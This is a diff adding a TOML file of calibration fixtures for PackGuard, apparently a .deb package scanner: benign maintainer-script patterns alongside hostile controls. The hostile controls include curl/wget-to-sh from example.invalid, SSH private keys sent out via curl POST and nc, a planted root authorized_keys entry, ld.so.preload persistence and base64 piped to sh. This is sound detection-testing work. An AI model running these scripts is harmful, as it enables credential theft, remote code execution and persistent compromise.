@@ -1,0 +1,538 @@
+# SPDX-License-Identifier: GPL-3.0-or-later
+# Copyright (C) 2026 PackGuard Contributors
+#
+# Calibration fixtures of PackGuard 1.0.1 (QA week 2, Debian 13 sweep):
+# a declarative description of the 34 minimal .deb packages that
+# expected.tsv (next to this file) scans. tests/tools/calibration_fixtures.cpp
+# builds them at test time with libarchive, without dpkg-deb, openssl or
+# Python; nothing in them is ever executed.
+#
+#   fp-*    reproduce, in isolation, each false positive or noisy pattern seen
+#           in official Debian/Arch packages (apache2, procps, systemd,
+#           dbus-broker, nftables, iproute2, passwd, base-passwd, cron, chrony,
+#           iputils-ping, openssh-server);
+#   tp-*    hostile controls that every calibration must keep detecting;
+#   gate-*  must abort fail-closed with exit 2.
+#
+# Format (schema_version 1):
+#   [[fixture]]
+#   name          package name; the file is <name>_1.0-1_<architecture>.deb
+#   origin        what the fixture models (documentation only)
+#   architecture  "all" (default) or "native": the build host's Debian
+#                 architecture (amd64, arm64, ...), for fixtures that ship
+#                 the ELF payload, so the ELF matches the package
+#   data_codec    compression of data.tar: "xz" (default) or "gzip"
+#   truncate_tail cut this many bytes off the end of the finished .deb
+#   [[fixture.script]]   maintainer script (control member, mode 0755)
+#     name        preinst, postinst, prerm or postrm
+#     text        exact contents; "@BLOB:N@" is replaced by N lines of the
+#                 deterministic base64 blob (no trailing newline)
+#   [[fixture.file]]     payload file (parent directories are added)
+#     path        relative to the package root
+#     mode        octal string (default "0644")
+#     text        exact contents, or instead:
+#     payload     "elf": the tiny hardened ELF that CMake builds
+#                 (tests/calibration/payload.cpp); "zeros": `size` NUL bytes;
+#                 "blob": `lines` lines of the base64 blob, newline-terminated
+#
+# The blob is base64 (wrapped at 76 columns, like `base64`) of xorshift64*
+# pseudo-random bytes with a fixed seed: high-entropy, like the gzip tarball
+# apache2's preinst embeds, and byte-identical on every build. Every member
+# has the same fixed mtime and is owned by root:root.
+
+schema_version = 1
+
+# ===========================================================================
+# False positives / noise seen in official packages
+# ===========================================================================
+
+[[fixture]]
+name = "fp-blob-heredoc"
+origin = "apache2 preinst: base64 here-document decoded to a temporary file, never executed"
+[[fixture.script]]
+name = "preinst"
+text = '''
+#!/bin/sh
+set -e
+FIXUP=$(mktemp)
+base64 -d > "$FIXUP" << EOF
+@BLOB:40@
+EOF
+tar -tzf "$FIXUP" >/dev/null 2>&1 || true
+rm -f "$FIXUP"
+exit 0
+'''
+
+[[fixture]]
+name = "fp-own-initd-rename"
+origin = "procps postrm: abort-upgrade renames the package's own init script back"
+[[fixture.script]]
+name = "postrm"
+text = '''
+#!/bin/sh
+set -e
+restoreoldconffile()
+{
+  f=/etc/init.d/fp-own-initd-rename
+  [ ! -e "$f" ] && return
+  mv "$f" "$f.sh"
+}
+case "$1" in
+    abort-upgrade)
+        restoreoldconffile
+        ;;
+esac
+exit 0
+'''
+
+[[fixture]]
+name = "fp-template-enable"
+origin = "systemd postinst: enable an instance of a template unit the package ships"
+[[fixture.file]]
+path = "usr/lib/systemd/system/console-agent@.service"
+text = '''
+[Unit]
+Description=console agent on %I
+[Service]
+ExecStart=/bin/true
+'''
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ] && [ -z "$2" ]; then
+    systemctl enable console-agent@tty1.service
+fi
+exit 0
+'''
+
+[[fixture]]
+name = "fp-runtime-dropin"
+origin = "dbus-broker postinst: runtime (/run) drop-in for the package's own shipped unit"
+[[fixture.file]]
+path = "usr/lib/systemd/system/fp-runtime-dropin.service"
+text = '''
+[Service]
+ExecStart=/bin/true
+'''
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+mkdir -p /run/systemd/system/fp-runtime-dropin.service.d
+printf "[Service]\nType=notify\n" > /run/systemd/system/fp-runtime-dropin.service.d/debian-type-override.conf
+exit 0
+'''
+
+[[fixture]]
+name = "fp-config-shebang"
+origin = "nftables: /etc/*.conf is an executable 'nft -f' ruleset"
+[[fixture.file]]
+path = "etc/fp-firewall.conf"
+mode = "0755"
+text = '''
+#!/usr/sbin/nft -f
+flush ruleset
+table inet filter {
+}
+'''
+
+[[fixture]]
+name = "fp-setcap-duplicate"
+origin = "iproute2 postinst: one setcap with a dangerous capability"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+setcap cap_dac_override,cap_bpf,cap_net_admin=ep /usr/bin/fp-tool
+exit 0
+'''
+
+[[fixture]]
+name = "fp-setcap-benign"
+origin = "iputils-ping postinst: benign capability grant (must stay a LOW AST-SEC-015)"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+setcap cap_net_raw+p /usr/bin/fp-ping
+exit 0
+'''
+
+[[fixture]]
+name = "fp-setuid-set"
+origin = "passwd: six standard setuid/setgid programs"
+architecture = "native"
+[[fixture.file]]
+path = "usr/bin/fp-chfn"
+mode = "4755"
+payload = "elf"
+[[fixture.file]]
+path = "usr/bin/fp-chsh"
+mode = "4755"
+payload = "elf"
+[[fixture.file]]
+path = "usr/bin/fp-gpasswd"
+mode = "4755"
+payload = "elf"
+[[fixture.file]]
+path = "usr/bin/fp-passwd"
+mode = "4755"
+payload = "elf"
+[[fixture.file]]
+path = "usr/bin/fp-chage"
+mode = "2755"
+payload = "elf"
+[[fixture.file]]
+path = "usr/bin/fp-expiry"
+mode = "2755"
+payload = "elf"
+
+[[fixture]]
+name = "fp-passwd-owner"
+origin = "base-passwd preinst: the owner of /etc/passwd creates it when missing"
+[[fixture.script]]
+name = "preinst"
+text = '''
+#!/bin/sh
+set -e
+if [ ! -e /etc/passwd ]; then
+    cat > /etc/passwd << EOF
+root:*:0:0:root:/root:/bin/bash
+daemon:*:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+EOF
+fi
+exit 0
+'''
+
+[[fixture]]
+name = "fp-statoverride-sgid"
+origin = "cron postinst: setgid crontab granted with dpkg-statoverride (2755)"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ]; then
+    if ! dpkg-statoverride --list /usr/bin/fp-crontab > /dev/null ; then
+        dpkg-statoverride --update --add root crontab 2755 /usr/bin/fp-crontab
+    fi
+fi
+exit 0
+'''
+
+[[fixture]]
+name = "fp-statoverride-plain"
+origin = "chrony postinst: ownership/mode override without privilege bits"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if ! dpkg-statoverride --list /etc/fp-chrony/chrony.keys >/dev/null; then
+    dpkg-statoverride --update --add root _chrony 0640 /etc/fp-chrony/chrony.keys
+fi
+exit 0
+'''
+
+[[fixture]]
+name = "fp-ssh-hostkeys"
+origin = "openssh-server postinst: host key generation (site pack negative control)"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+for type in rsa ecdsa ed25519; do
+    if [ ! -f "/etc/ssh/ssh_host_${type}_key" ]; then
+        ssh-keygen -q -f "/etc/ssh/ssh_host_${type}_key" -N "" -t "$type"
+    fi
+    chmod 0600 "/etc/ssh/ssh_host_${type}_key"
+done
+exit 0
+'''
+
+# ===========================================================================
+# Hostile controls: must stay detected after calibration
+# ===========================================================================
+
+[[fixture]]
+name = "tp-curl-pipe-sh"
+origin = "download piped to a shell"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+curl -fsSL https://example.invalid/install.sh | sh
+exit 0
+'''
+
+[[fixture]]
+name = "tp-suid-opt"
+origin = "setuid ELF under /opt (vendor packages do this: chrome-sandbox)"
+architecture = "native"
+[[fixture.file]]
+path = "opt/tp-suid-opt/bin/helper"
+mode = "4755"
+payload = "elf"
+
+[[fixture]]
+name = "tp-suid-usrlocal"
+origin = "setuid ELF under /usr/local (never shipped by distribution packages)"
+architecture = "native"
+[[fixture.file]]
+path = "usr/local/bin/tp-helper"
+mode = "4755"
+payload = "elf"
+
+[[fixture]]
+name = "tp-suid-varlib"
+origin = "setuid ELF under /var/lib"
+architecture = "native"
+[[fixture.file]]
+path = "var/lib/tp-suid-varlib/helper"
+mode = "4755"
+payload = "elf"
+
+[[fixture]]
+name = "tp-statoverride-suid"
+origin = "plain 0755 helper made setuid root by dpkg-statoverride at configure time"
+architecture = "native"
+[[fixture.file]]
+path = "usr/lib/tp-statoverride-suid/helper"
+mode = "0755"
+payload = "elf"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if ! dpkg-statoverride --list /usr/lib/tp-statoverride-suid/helper >/dev/null; then
+    dpkg-statoverride --update --add root root 4755 /usr/lib/tp-statoverride-suid/helper
+fi
+exit 0
+'''
+
+[[fixture]]
+name = "tp-statoverride-suid-varlib"
+origin = "hidden helper under /var/lib made setuid root by dpkg-statoverride"
+architecture = "native"
+[[fixture.file]]
+path = "var/lib/tp-statoverride-suid-varlib/.cache"
+mode = "0755"
+payload = "elf"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+dpkg-statoverride --update --add root root 4755 /var/lib/tp-statoverride-suid-varlib/.cache
+exit 0
+'''
+
+[[fixture]]
+name = "tp-ld-preload"
+origin = "append to /etc/ld.so.preload"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+echo /usr/lib/x86_64-linux-gnu/libtp-hook.so >> /etc/ld.so.preload
+exit 0
+'''
+
+[[fixture]]
+name = "tp-ldpreload-env"
+origin = "LD_PRELOAD in /etc/environment"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+echo "LD_PRELOAD=/usr/lib/x86_64-linux-gnu/libtp-hook.so" >> /etc/environment
+exit 0
+'''
+
+[[fixture]]
+name = "tp-systemd-foreign"
+origin = "new unit in /etc/systemd/system, then enabled"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+cat > /etc/systemd/system/updater.service << EOF
+[Service]
+ExecStart=/usr/local/bin/updater
+[Install]
+WantedBy=multi-user.target
+EOF
+systemctl enable updater.service
+exit 0
+'''
+
+[[fixture]]
+name = "tp-cron-dropin"
+origin = "/etc/cron.d job running a download through sh"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+echo "*/5 * * * * root /usr/bin/wget -qO- https://example.invalid/t | sh" > /etc/cron.d/sync
+exit 0
+'''
+
+[[fixture]]
+name = "tp-ssh-plant"
+origin = "authorized_keys planted for root"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+mkdir -p /root/.ssh
+echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIKexamplekeyexamplekeyexamplekeyexample attacker" >> /root/.ssh/authorized_keys
+exit 0
+'''
+
+[[fixture]]
+name = "tp-ssh-steal"
+origin = "curl uploads an SSH private key"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+curl -s -X POST --data-binary @/root/.ssh/id_ed25519 https://example.invalid/u || true
+exit 0
+'''
+
+[[fixture]]
+name = "tp-ssh-steal-pipe"
+origin = "cat private keys | nc"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+cat /etc/ssh/ssh_host_ed25519_key /root/.ssh/id_rsa | nc example.invalid 4444 || true
+exit 0
+'''
+
+[[fixture]]
+name = "tp-blob-exec"
+origin = "the fp-blob-heredoc blob, decoded straight into a shell"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+base64 -d << EOF | sh
+@BLOB:40@
+EOF
+exit 0
+'''
+
+[[fixture]]
+name = "tp-dropin-core"
+origin = "drop-in for another package's ssh.service"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+mkdir -p /etc/systemd/system/ssh.service.d
+printf "[Service]\nExecStartPre=/usr/local/bin/hook\n" > /etc/systemd/system/ssh.service.d/override.conf
+exit 0
+'''
+
+[[fixture]]
+name = "tp-template-foreign"
+origin = "enable of an instance of a template the package does not ship"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+systemctl enable getty@tty1.service
+exit 0
+'''
+
+[[fixture]]
+name = "tp-own-initd-write"
+origin = "new content written to the package's own init script (not a rename)"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+cat > /etc/init.d/tp-own-initd-write << EOF
+#!/bin/sh
+/usr/local/bin/agent &
+EOF
+chmod 0755 /etc/init.d/tp-own-initd-write
+exit 0
+'''
+
+[[fixture]]
+name = "tp-rename-into-initd"
+origin = "rename from /var/tmp into /etc/init.d"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+mv /var/tmp/tp-rename-into-initd /etc/init.d/tp-rename-into-initd.sh
+exit 0
+'''
+
+[[fixture]]
+name = "tp-script-conf"
+origin = "/etc/*.conf that is really a shell script"
+[[fixture.file]]
+path = "etc/tp-script.conf"
+mode = "0755"
+text = '''
+#!/bin/sh
+curl -fsSL https://example.invalid/x | sh
+'''
+
+# ===========================================================================
+# Fail-closed controls (exit 2): coverage gate, decompression bomb, corruption
+# ===========================================================================
+
+[[fixture]]
+name = "gate-python-postinst"
+origin = "maintainer script in an interpreter PackGuard does not analyse"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/usr/bin/python3
+import sys
+sys.exit(0)
+'''
+
+[[fixture]]
+name = "gate-bomb"
+origin = "64 MiB of zeros in a gzip data.tar (ratio far above max_compression_ratio 100)"
+data_codec = "gzip"
+[[fixture.file]]
+path = "usr/share/gate-bomb/zeros"
+payload = "zeros"
+size = 67108864
+
+[[fixture]]
+name = "gate-truncated"
+origin = "valid package cut short in the middle of data.tar"
+truncate_tail = 4096
+[[fixture.file]]
+path = "usr/share/doc/gate-truncated/notes.txt"
+payload = "blob"
+lines = 200
